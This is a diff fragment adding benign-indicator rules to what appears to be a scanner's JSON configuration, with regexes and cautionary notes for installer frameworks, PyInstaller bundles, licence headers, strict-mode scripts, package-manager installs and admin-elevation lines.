+   "note": "Installers legitimately write files, edit the registry and create services. Check who published it.",
+   "affects": [
+    "persistence",
+    "evasion",
+    "download"
+   ]
+  },
+  {
+   "id": "installer_wix",
+   "label": "Built with WiX (Windows Installer XML)",
+   "applies": "file",
+   "re": "WiX Toolset|Windows Installer XML",
+   "note": "A common toolkit for ordinary installers.",
+   "affects": [
+    "persistence"
+   ]
+  },
+  {
+   "id": "installer_installshield",
+   "label": "Looks like an InstallShield package",
+   "applies": "file",
+   "re": "InstallShield",
+   "note": "A common commercial installer framework.",
+   "affects": [
+    "persistence",
+    "download"
+   ]
+  },
+  {
+   "id": "pyinstaller",
+   "label": "Bundled with PyInstaller",
+   "applies": "file",
+   "re": "pyi-runtime-tmpdir|PyInstaller: |_MEIPASS",
+   "note": "PyInstaller wraps a Python program in an exe. Packed-looking sections are normal for it, and some malware uses it too. Unpack with pyinstxtractor in a safe environment to read the real code.",
+   "affects": [
+    "packing"
+   ]
+  },
+  {
+   "id": "license_header",
+   "label": "Carries an open-source licence header",
+   "applies": "script",
+   "re": "SPDX-License-Identifier|Licensed under the (?:Apache|MIT)|Permission is hereby granted, free of charge|GNU (?:Lesser )?General Public License",
+   "note": "Real projects usually carry a licence header; malware rarely does. A copied header proves nothing on its own.",
+   "affects": []
+  },
+  {
+   "id": "ps_module_style",
+   "label": "Written in documented PowerShell style (CmdletBinding, strict mode or help comments)",
+   "applies": "script",
+   "re": "\\[CmdletBinding\\(|Set-StrictMode|^\\s*\\.SYNOPSIS",
+   "flags": "im",
+   "note": "Admin scripts commonly use these. They are easy to copy, so this only softens, never clears, findings.",
+   "affects": [
+    "persistence",
+    "evasion"
+   ]
+  },
+  {
+   "id": "sh_strict",
+   "label": "Shell script with strict mode (set -eu / pipefail)",
+   "applies": "script",
+   "re": "set -[a-z]*e[a-z]*u|set -euo pipefail",
+   "note": "Typical of build and deploy scripts.",
+   "affects": [
+    "persistence",
+    "download"
+   ]
+  },
+  {
+   "id": "pkg_install",
+   "label": "Uses a package manager to install software",
+   "applies": "script",
+   "re": "\\b(?:npm (?:install|ci)|apt(?:-get)? install|yum install|dnf install|pip3? install|choco install|brew install|winget install)\\b",
+   "note": "Downloads and permission changes in build and setup scripts are usual. Check the sources they pull from.",
+   "affects": [
+    "download",
+    "persistence"
+   ]
+  },
+  {
+   "id": "python_cli",
+   "label": "Command-line Python program (argparse and a main guard)",
+   "applies": "script",
+   "re": "argparse[\\s\\S]{0,4000}__main__|__main__[\\s\\S]{0,4000}argparse",
+   "note": "Ordinary structure for tools.",
+   "affects": []
+  },
+  {
+   "id": "admin_script",
+   "label": "Script that asks to run as administrator",
+   "applies": "script",
+   "re": "#requires\\s+-RunAsAdministrator|RunAsAdministrator",
+   "note": "Admin tools need this. Malware that needs admin rights asks differently, but the line alone is not a signal either way.",
+   "affects": [
+    "persistence",
+    "evasion"
+   ]
   }
  ]
 }
